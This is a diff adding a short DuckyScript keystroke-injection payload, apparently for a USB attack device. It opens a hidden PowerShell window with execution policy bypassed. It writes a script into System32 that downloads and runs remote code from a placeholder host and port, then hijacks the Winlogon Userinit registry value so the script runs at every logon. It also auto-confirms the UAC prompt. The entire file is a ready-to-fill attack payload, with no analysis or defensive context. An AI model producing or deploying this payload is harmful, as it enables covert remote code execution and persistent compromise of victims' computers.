@@ -1,0 +1,12 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$k='HKLM:\SOFTWARE\Microsoft\Windows
+STRING  NT\CurrentVersion\Winlogon';$c=(Get-ItemProperty
+STRING  $k).Userinit;$n='C:\Windows\System32\u.ps1';Set-Content $n 'IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';Set-ItemProperty $k Userinit
+STRING  ($c+' powershell -w hidden -nop -ep bypass -File '+$n)"
+ENTER
+DELAY 2500
+ALT y
